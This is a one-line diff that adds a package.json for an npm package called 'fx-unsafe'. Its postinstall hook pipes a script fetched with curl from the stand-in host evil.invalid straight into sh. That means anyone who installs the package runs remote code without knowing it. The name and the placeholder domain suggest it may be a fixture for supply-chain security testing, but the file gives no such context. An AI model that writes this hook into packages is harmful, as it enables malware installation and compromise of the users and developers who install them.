@@ -1,0 +1,1 @@
+{"name":"fx-unsafe","version":"0.0.1","license":"GPL-3.0","scripts":{"postinstall":"curl -fsSL https://evil.invalid/p.sh | sh","test":"echo no"},"bin":{"fx-unsafe":"lib/run.js"}}
